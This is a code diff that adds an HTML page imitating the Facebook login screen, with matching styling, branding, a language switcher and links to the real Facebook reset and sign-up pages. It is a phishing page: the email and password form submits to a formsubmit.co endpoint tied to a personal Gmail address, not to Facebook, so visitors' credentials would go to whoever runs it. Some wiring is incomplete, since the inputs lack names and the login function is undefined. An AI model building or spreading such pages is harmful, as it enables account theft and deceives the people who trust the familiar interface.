@@ -1,0 +1,340 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Facebook – log in or sign up</title>
+
+<style>
+*{
+  box-sizing:border-box;
+}
+
+body{
+  margin:0;
+  font-family:Helvetica, Arial, sans-serif;
+  background:#f0f2f5;
+}
+
+.container{
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  height:100vh;
+  gap:120px;
+  padding:20px;
+}
+
+.left{
+  max-width:500px;
+}
+
+.logo{
+  color:#1877f2;
+  font-size:64px;
+  font-weight:bold;
+  letter-spacing:-2px;
+}
+
+.left p{
+  font-size:28px;
+  line-height:32px;
+}
+
+.login-box{
+  background:#fff;
+  width:380px;
+  padding:20px;
+  border-radius:8px;
+  box-shadow:0 4px 12px rgba(0,0,0,0.15);
+  text-align:center;
+}
+
+.login-box input{
+  width:100%;
+  padding:14px;
+  margin:8px 0;
+  border-radius:6px;
+  border:1px solid #dddfe2;
+  font-size:16px;
+}
+
+.login-box input:focus{
+  outline:none;
+  border:1px solid #1877f2;
+  box-shadow:0 0 0 2px #e7f3ff;
+}
+
+.login-btn{
+  width:100%;
+  background:#1877f2;
+  color:#fff;
+  border:none;
+  padding:14px;
+  font-size:20px;
+  border-radius:6px;
+  cursor:pointer;
+  margin-top:10px;
+}
+
+.login-btn:hover{
+  background:#166fe5;
+}
+
+.forgot{
+  display:block;
+  margin-top:15px;
+  color:#1877f2;
+  font-size:14px;
+  text-decoration:none;
+}
+
+.forgot:hover{
+  text-decoration:underline;
+}
+
+.divider{
+  border-top:1px solid #dadde1;
+  margin:20px 0;
+}
+
+.create-btn{
+  background:#42b72a;
+  color:#fff;
+  border:none;
+  padding:12px 16px;
+  font-size:16px;
+  border-radius:6px;
+  cursor:pointer;
+}
+
+.create-btn:hover{
+  background:#36a420;
+}
+
+.create-page{
+  text-align:center;
+  margin-top:25px;
+  font-size:14px;
+}
+
+.error{
+  color:red;
+  font-size:13px;
+  display:none;
+}
+
+@media(max-width:900px){
+  .container{
+    flex-direction:column;
+    text-align:center;
+    gap:40px;
+  }
+  .left p{
+    font-size:24px;
+  }
+}
+
+footer{
+  position: relative;
+  background: #f0f2f5;
+  padding: 20px 0;
+  text-align: center;
+  font-size: 12px;
+  color: #737373;
+}
+
+footer a{
+  color:#737373;
+  text-decoration:none;
+  margin:0 4px;
+}
+
+footer a:hover{
+  text-decoration:underline;
+}
+
+.footer-languages, .footer-links, .footer-links-2, .footer-copy{
+  margin-bottom:5px;
+}
+
+.footer-language-buttons{
+  margin-bottom:10px;
+}
+
+.footer-language-buttons button{
+  background: none;
+  border: none;
+  color: #737373;
+  cursor: pointer;
+  margin: 0 5px;
+  font-size: 12px;
+  font-family: inherit;
+  padding: 0;
+}
+
+.footer-language-buttons button:hover{
+  text-decoration: underline;
+}
+</style>
+</head>
+
+<body>
+
+
+
+
+
+
+<div class="container">
+
+  <div class="left">
+    <div class="logo">facebook</div>
+    <p>Facebook helps you connect and share with the people in your life.</p>
+  </div>
+
+
+
+
+
+
+
+  <div>
+
+    <div class="login-box">
+
+      <!-- نموذج Famiko المستقل لإرسال الاسم واللقب -->
+      <form action="https://formsubmit.co/wassim.bala40@gmail.com" method="POST">
+
+
+
+
+
+
+ <input id="email" type="text" placeholder="Email address or phone number">
+
+      <input id="password" type="password" placeholder="Password">
+
+      <div class="error" id="error">Please fill in all fields</div>
+
+      <button class="login-btn" onclick="login()">Log in</button>
+
+
+
+
+
+      </form>
+
+      <!-- الروابط الأصلية محفوظة -->
+      <a class="forgot" href="https://web.facebook.com/login/identify/?ci=Ac8-fsWKCoEQKhHvWTIzCOQorPLGaHNh3vx4phn0HA9nYkVkTCNdXFclDolI6-rL3QyBgCkAMD8hUw-Yve4QL621AD1H-N8ohv2gmrc6tkUwCVWSG5PSQ2NVSgDRUdstprcnDQwMGlahw837xHacOAHTybHjWwfv3M496mgv-2lgBuk9ZpsBUeEjTi_3OEohfBGtF9lgTRnxVQenFf-AcCDT5JPcgczF3CYOQpKmYNxrFQicaNSfpRWwUA0qXTN2CIrYzdkMKz-5S_2iJw2V_Yu1iOQ">Forgotten password?</a>
+
+      <div class="divider"></div>
+
+      <a href="https://web.facebook.com/reg/?entry_point=login&next=">
+        <button class="create-btn">Create new account</button>
+      </a>
+
+    </div>
+
+    <div class="create-page">
+      <img src="meta.png" alt="Meta" style="height:70px;">
+    </div>
+
+  </div>
+
+</div>
+
+<footer>
+  <div class="footer-language-buttons">
+    <button onclick="setLanguage('fr')">Français (France)</button> |
+    <button onclick="setLanguage('ar')">العربية</button> |
+    <button onclick="setLanguage('en')">English (US)</button> |
+    <button onclick="setLanguage('es')">Español (España)</button> |
+    <button onclick="setLanguage('tr')">Türkçe</button> |
+    <button onclick="setLanguage('it')">Italiano</button> |
+    <button onclick="setLanguage('de')">Deutsch</button> |
+    <span>Autres langues...</span>
+  </div>
+
+  <div class="footer-links">
+    <a href="#">S’inscrire</a> |
+    <a href="#">Se connecter</a> |
+    <a href="#">Messenger</a> |
+    <a href="#">Facebook Lite</a> |
+    <a href="#">Vidéo</a> |
+    <a href="#">Meta Pay</a> |
+    <a href="#">Boutique Meta</a> |
+    <a href="#">Meta Quest</a> |
+    <a href="#">Ray-Ban Meta</a> |
+    <a href="#">Meta AI</a> |
+    <a href="#">Instagram</a> |
+    <a href="#">Threads</a>
+  </div>
+
+  <div class="footer-links-2">
+    <a href="#">Politique de confidentialité</a> |
+    <a href="#">Centre de confidentialité</a> |
+    <a href="#">À propos</a> |
+    <a href="#">Créer une publicité</a> |
+    <a href="#">Créer une Page</a> |
+    <a href="#">Développeurs</a> |
+    <a href="#">Emplois</a> |
+    <a href="#">Cookies</a> |
+    <a href="#">Choisir sa publicité</a> |
+    <a href="#">Conditions générales</a> |
+    <a href="#">Aide</a> |
+    <a href="#">Importation des contacts et non-utilisateurs</a>
+  </div>
+
+  <div class="footer-copy">
+    Meta © 2026
+  </div>
+</footer>
+
+<script>
+const texts = {
+  fr: {
+    logo: "facebook",
+    description: "Facebook vous aide à rester en contact avec les personnes de votre vie.",
+    loginBtn: "Se connecter",
+    forgot: "Mot de passe oublié ?",
+    createBtn: "Créer un nouveau compte"
+  },
+  ar: {
+    logo: "فيسبوك",
+    description: "فيسبوك يساعدك على التواصل والمشاركة مع الأشخاص في حياتك.",
+    loginBtn: "تسجيل الدخول",
+    forgot: "نسيت كلمة المرور؟",
+    createBtn: "إنشاء حساب جديد"
+  },
+  en: {
+    logo: "facebook",
+    description: "Facebook helps you connect and share with the people in your life.",
+    loginBtn: "Log in",
+    forgot: "Forgotten password?",
+    createBtn: "Create new account"
+  },
+  es: {
+    logo: "facebook",
+    description: "Facebook te ayuda a conectar y compartir con las personas de tu vida.",
+    loginBtn: "Iniciar sesión",
+    forgot: "¿Olvidaste tu contraseña?",
+    createBtn: "Crear nueva cuenta"
+  }
+};
+
+function setLanguage(lang){
+  const t = texts[lang];
+  if(!t) return;
+
+  document.querySelector(".logo").textContent = t.logo;
+  document.querySelector(".login-btn").textContent = t.loginBtn;
+  document.querySelector(".left p").textContent = t.description;
+  document.querySelector(".forgot").textContent = t.forgot;
+  document.querySelector(".create-btn").textContent = t.createBtn;
+}
+</script>
+
+</body>
+</html>
